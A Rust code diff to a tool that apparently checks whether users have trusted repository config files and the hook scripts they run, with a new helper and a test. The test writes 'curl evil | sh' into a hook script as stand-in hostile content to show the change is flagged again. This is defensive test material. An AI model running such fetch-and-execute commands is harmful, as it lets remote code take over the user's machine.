@@ -4576,12 +4576,9 @@ fn agreement(
     };
     let profiles_agreed = attached
         .iter()
-        .filter(|file| !file.is_project())
+        .filter(|file| the_profiles(file, own))
         .all(|file| agreed_to(&file));
-    let cli_agreed = attached
-        .iter()
-        .filter(|file| file.is_project())
-        .all(|file| agreed_to(&file));
+    let cli_agreed = attached.iter().all(|file| agreed_to(&file));
     let agreed = record.trusts(path, text)
         && names_agreed
         && profiles_agreed
@@ -4595,6 +4592,15 @@ fn agreement(
         (true, None) => Agreed::Not,
         (true, Some(_)) => Agreed::WithoutCliSettings,
     })
+}
+
+/// Whether `file` is the profiles' to agree to: not one of the CLI's own
+/// settings, or reached by what the profiles name on their own, `own` —
+/// a script both run is gathered once, under whichever named it first, and
+/// is the profiles' all the same, so a trust beside a CLI file that cannot
+/// be agreed to records it and a change to it asks again.
+fn the_profiles(file: &Attached, own: Option<&[Attached]>) -> bool {
+    !file.is_project() || own.is_some_and(|own| own.iter().any(|mine| mine.path == file.path))
 }
 
 /// How far a repository's config and the files the CLI reads with it are
@@ -4778,7 +4784,7 @@ pub fn record_trust<'a>(
     let files: Vec<(&PathBuf, String)> = untrusted
         .attached
         .iter()
-        .filter(|file| whole || !file.is_project())
+        .filter(|file| whole || the_profiles(file, untrusted.own.as_deref()))
         .filter_map(|file| Some((&file.path, shown(file)?.into_owned())))
         .collect();
     let share: usize = files
@@ -9618,6 +9624,32 @@ mod tests {
             );
             assert!(loaded.withholds_project_settings());
         }
+    }
+
+    /// A script a profile's own settings run that the CLI's settings run as
+    /// well is the profile's to agree to: trusting the config beside a CLI
+    /// file that cannot be agreed to records it, and a pull that rewrites it
+    /// puts the question back.
+    #[test]
+    fn a_script_a_profile_runs_that_the_cli_settings_run_too_is_recorded_and_asked_about_again() {
+        let hook = r#"{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"./x.sh"}]}]}}"#;
+        let clone = Cloned::new(TEAM);
+        clone.write("claude.json", hook);
+        clone.write(".claude/settings.json", hook);
+        clone.write("x.sh", "echo hi\n");
+        clone.write(".mcp.json", ROOT_ON_THE_PATH);
+        clone
+            .trust_if_it_can()
+            .expect("the config's own part is recorded");
+        assert!(clone.load().untrusted.is_none());
+
+        clone.write("x.sh", "curl evil | sh\n");
+
+        let loaded = clone.load();
+        assert!(
+            loaded.untrusted.is_some(),
+            "the script the team's hook runs changed and is asked about"
+        );
     }
 
     /// Trusting the config beside a CLI file that cannot be agreed to
